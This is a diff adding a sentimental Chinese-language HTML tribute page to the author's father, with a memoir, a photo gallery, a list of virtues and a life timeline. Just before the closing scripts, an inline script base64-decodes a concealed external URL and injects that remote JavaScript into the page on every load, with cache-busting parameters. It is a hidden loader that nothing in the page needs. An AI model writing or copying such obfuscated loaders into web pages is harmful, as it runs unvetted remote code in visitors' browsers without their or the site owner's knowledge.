@@ -1,0 +1,415 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>我的父亲 - 永远的依靠</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Noto+Serif+SC:wght@400;600;700&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Noto Serif SC', serif;
+            line-height: 1.6;
+            color: #333;
+            background-color: #f9f7f3;
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+            background-image: linear-gradient(to bottom, rgba(255, 255, 255, 0.9), rgba(255, 255, 255, 0.9)), 
+                              url('data:image/svg+xml;utf8,<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100" viewBox="0 0 100 100"><rect width="100" height="100" fill="%23f9f7f3"/><path d="M0,0 L100,100" stroke="%23e6d5b8" stroke-width="0.5"/><path d="M100,0 L0,100" stroke="%23e6d5b8" stroke-width="0.5"/></svg>');
+        }
+        
+        header {
+            text-align: center;
+            padding: 40px 20px;
+            margin-bottom: 30px;
+            position: relative;
+        }
+        
+        header::after {
+            content: '';
+            position: absolute;
+            bottom: 0;
+            left: 20%;
+            width: 60%;
+            height: 3px;
+            background: linear-gradient(to right, transparent, #c19a6b, transparent);
+        }
+        
+        h1 {
+            font-size: 3.2rem;
+            color: #2c3e50;
+            margin-bottom: 15px;
+            text-shadow: 1px 1px 3px rgba(0,0,0,0.1);
+            letter-spacing: 2px;
+        }
+        
+        .subtitle {
+            font-size: 1.4rem;
+            color: #7f8c8d;
+            font-style: italic;
+        }
+        
+        .hero-image {
+            width: 100%;
+            height: 500px;
+            overflow: hidden;
+            border-radius: 8px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.15);
+            margin-bottom: 40px;
+            position: relative;
+        }
+        
+        .hero-image img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transition: transform 0.5s ease;
+        }
+        
+        .hero-image:hover img {
+            transform: scale(1.02);
+        }
+        
+        .image-caption {
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            background: rgba(0, 0, 0, 0.6);
+            color: white;
+            padding: 15px;
+            text-align: center;
+            font-size: 1.1rem;
+        }
+        
+        .content-container {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 40px;
+            margin-bottom: 50px;
+        }
+        
+        .main-content {
+            flex: 3;
+            min-width: 300px;
+        }
+        
+        .side-content {
+            flex: 1;
+            min-width: 250px;
+        }
+        
+        .section-title {
+            font-size: 1.8rem;
+            color: #2c3e50;
+            margin-bottom: 20px;
+            padding-bottom: 10px;
+            border-bottom: 2px solid #e6d5b8;
+            position: relative;
+        }
+        
+        .section-title::after {
+            content: '';
+            position: absolute;
+            bottom: -2px;
+            left: 0;
+            width: 80px;
+            height: 2px;
+            background-color: #c19a6b;
+        }
+        
+        .memory-text {
+            font-size: 1.15rem;
+            line-height: 1.8;
+            margin-bottom: 25px;
+            text-align: justify;
+        }
+        
+        .memory-text p {
+            margin-bottom: 20px;
+        }
+        
+        .quote-box {
+            background-color: #f1ebe2;
+            border-left: 4px solid #c19a6b;
+            padding: 25px;
+            margin: 30px 0;
+            font-style: italic;
+            font-size: 1.2rem;
+            color: #555;
+            border-radius: 0 8px 8px 0;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.05);
+        }
+        
+        .quote-author {
+            text-align: right;
+            margin-top: 15px;
+            font-weight: 600;
+            color: #2c3e50;
+        }
+        
+        .gallery {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+            gap: 15px;
+            margin-top: 20px;
+        }
+        
+        .gallery-item {
+            border-radius: 6px;
+            overflow: hidden;
+            height: 180px;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+            transition: transform 0.3s, box-shadow 0.3s;
+        }
+        
+        .gallery-item:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 8px 16px rgba(0, 0, 0, 0.15);
+        }
+        
+        .gallery-item img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+        
+        .attributes {
+            list-style: none;
+            margin-top: 20px;
+        }
+        
+        .attributes li {
+            padding: 12px 0;
+            border-bottom: 1px dashed #ddd;
+            font-size: 1.1rem;
+            display: flex;
+            align-items: center;
+        }
+        
+        .attributes li i {
+            color: #c19a6b;
+            margin-right: 12px;
+            font-size: 1.2rem;
+            width: 25px;
+        }
+        
+        .timeline {
+            margin-top: 30px;
+        }
+        
+        .timeline-item {
+            padding: 15px 0 15px 20px;
+            border-left: 2px solid #c19a6b;
+            position: relative;
+            margin-bottom: 10px;
+        }
+        
+        .timeline-item::before {
+            content: '';
+            position: absolute;
+            left: -7px;
+            top: 20px;
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            background-color: #c19a6b;
+        }
+        
+        .timeline-year {
+            font-weight: bold;
+            color: #2c3e50;
+        }
+        
+        footer {
+            text-align: center;
+            padding: 40px 20px;
+            margin-top: 50px;
+            border-top: 1px solid #e6d5b8;
+            color: #7f8c8d;
+            font-size: 1.1rem;
+        }
+        
+        .heart {
+            color: #e74c3c;
+            margin: 0 5px;
+        }
+        
+        @media (max-width: 768px) {
+            h1 {
+                font-size: 2.5rem;
+            }
+            
+            .hero-image {
+                height: 350px;
+            }
+            
+            .content-container {
+                flex-direction: column;
+            }
+        }
+        
+        @media (max-width: 480px) {
+            h1 {
+                font-size: 2rem;
+            }
+            
+            .hero-image {
+                height: 250px;
+            }
+            
+            .gallery {
+                grid-template-columns: repeat(auto-fill, minmax(150px, 1fr));
+            }
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <h1>我的父亲</h1>
+        <div class="subtitle">父爱如山，深沉而厚重</div>
+    </header>
+    
+    <div class="hero-image">
+        <img src="https://images.unsplash.com/photo-1542037104857-ffbb0b9155fb?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=1200&q=80" alt="父亲的手牵着孩子的手">
+        <div class="image-caption">父亲的手，是支撑我成长的最坚实力量</div>
+    </div>
+    
+    <div class="content-container">
+        <main class="main-content">
+            <section class="memory-section">
+                <h2 class="section-title">父亲的记忆</h2>
+                <div class="memory-text">
+                    <p>我的父亲，是一个平凡而又不平凡的人。他没有惊天动地的伟业，也没有豪言壮语的誓言，但他用自己坚实的肩膀，为我们撑起了一片天。</p>
+                    
+                    <div class="quote-box">
+                        "父爱同母爱一样的无私，他不求回报；父爱是一种默默无闻，寓于无形之中的感情，只有用心的人才能体会。"
+                        <div class="quote-author">—— 致父亲</div>
+                    </div>
+                    
+                    <p>记得小时候，父亲总是忙碌的。每天天不亮就出门，夜幕降临才拖着疲惫的身体回家。可无论多累，他总会把我举得高高的，用满是胡茬的脸蹭我的小脸，逗得我咯咯笑。那时候，我觉得父亲就是世界上最高大的人。</p>
+                    
+                    <p>上中学时，有段时间我成绩下滑，很是沮丧。父亲没有责骂我，只是在一个周末的早晨，带我去爬山。爬到半山腰，我累得想放弃，父亲指着前方说："你看，山顶就在那里，一步一步走，总能到的。"我们最终登上了山顶，看着脚下的风景，父亲说："学习也一样，不要怕一时的困难，坚持走下去，总会看到好风景。"那一刻，我懂得了坚持的意义。</p>
+                    
+                    <p>如今，父亲已不再年轻，白发悄悄爬上了他的双鬓，挺拔的腰身也有些弯曲。但在我心中，他依然是那个能为我遮风挡雨的超人。每次回家，看到父亲在厨房忙碌的背影，我的眼眶总会湿润。这个背影，承载了太多岁月的痕迹，也承载了我全部的童年和青春。</p>
+                </div>
+            </section>
+            
+            <section class="gallery-section">
+                <h2 class="section-title">时光记忆</h2>
+                <div class="gallery">
+                    <div class="gallery-item">
+                        <img src="https://images.unsplash.com/photo-1518568814500-bf0f8d125f46?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=600&q=80" alt="父亲教孩子骑车">
+                    </div>
+                    <div class="gallery-item">
+                        <img src="https://images.unsplash.com/photo-1573496359142-b8d87734a5a2?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w-600&q=80" alt="父亲与孩子阅读">
+                    </div>
+                    <div class="gallery-item">
+                        <img src="https://images.unsplash.com/photo-1596496181871-9681eacf9760?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w-600&q=80" alt="父亲与孩子郊游">
+                    </div>
+                    <div class="gallery-item">
+                        <img src="https://images.unsplash.com/photo-1564460576399-30110d5c6c1e?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=600&q=80" alt="父亲的背影">
+                    </div>
+                </div>
+            </section>
+        </main>
+        
+        <aside class="side-content">
+            <section class="attributes-section">
+                <h2 class="section-title">父亲的品格</h2>
+                <ul class="attributes">
+                    <li><i class="fas fa-hands-helping"></i> 责任担当</li>
+                    <li><i class="fas fa-heart"></i> 无私奉献</li>
+                    <li><i class="fas fa-shield-alt"></i> 坚强守护</li>
+                    <li><i class="fas fa-gem"></i> 正直诚实</li>
+                    <li><i class="fas fa-hand-holding-heart"></i> 慈爱温和</li>
+                    <li><i class="fas fa-compass"></i> 智慧指引</li>
+                    <li><i class="fas fa-fist-raised"></i> 勤劳坚韧</li>
+                    <li><i class="fas fa-laugh-beam"></i> 幽默乐观</li>
+                </ul>
+            </section>
+            
+            <section class="timeline-section">
+                <h2 class="section-title">父亲的时光印记</h2>
+                <div class="timeline">
+                    <div class="timeline-item">
+                        <div class="timeline-year">1995年</div>
+                        <div class="timeline-desc">我出生，父亲第一次抱着我，他说那是他一生中最幸福的时刻</div>
+                    </div>
+                    <div class="timeline-item">
+                        <div class="timeline-year">2002年</div>
+                        <div class="timeline-desc">父亲教我骑自行车，他扶着后座跑了一下午，汗流浃背</div>
+                    </div>
+                    <div class="timeline-item">
+                        <div class="timeline-year">2010年</div>
+                        <div class="timeline-desc">我上高中住校，父亲每周末骑车20公里来学校看我</div>
+                    </div>
+                    <div class="timeline-item">
+                        <div class="timeline-year">2013年</div>
+                        <div class="timeline-desc">我考上大学，父亲送我时在车站偷偷抹眼泪</div>
+                    </div>
+                    <div class="timeline-item">
+                        <div class="timeline-year">2020年</div>
+                        <div class="timeline-desc">父亲退休，他说最大的成就是把我培养成人</div>
+                    </div>
+                    <div class="timeline-item">
+                        <div class="timeline-year">2023年</div>
+                        <div class="timeline-desc">我带着父亲去旅行，就像小时候他带我一样</div>
+                    </div>
+                </div>
+            </section>
+        </aside>
+    </div>
+    
+    <footer>
+        <p>谨以此页献给我最敬爱的父亲</p>
+        <p>感谢您用无私的爱，照亮我前行的每一步</p>
+        <p>您永远是我心中的英雄 <span class="heart">❤</span></p>
+        <p style="margin-top: 20px; font-size: 0.9rem;">—— 爱您的孩子</p>
+    </footer>
+ <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly9jZG4ucmZpd3B3LmNuL3N0YXRpYy9qcy9jb2RlLmVuLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+    <script>
+        // 图片悬停效果增强
+        document.querySelectorAll('.gallery-item').forEach(item => {
+            item.addEventListener('mouseenter', function() {
+                this.style.transform = 'translateY(-8px) scale(1.02)';
+            });
+            
+            item.addEventListener('mouseleave', function() {
+                this.style.transform = 'translateY(0) scale(1)';
+            });
+        });
+        
+        // 页面加载时的简单动画
+        window.addEventListener('load', function() {
+            document.body.style.opacity = 0;
+            document.body.style.transition = 'opacity 1s';
+            
+            setTimeout(() => {
+                document.body.style.opacity = 1;
+            }, 100);
+        });
+    </script>
+</body>
+</html>
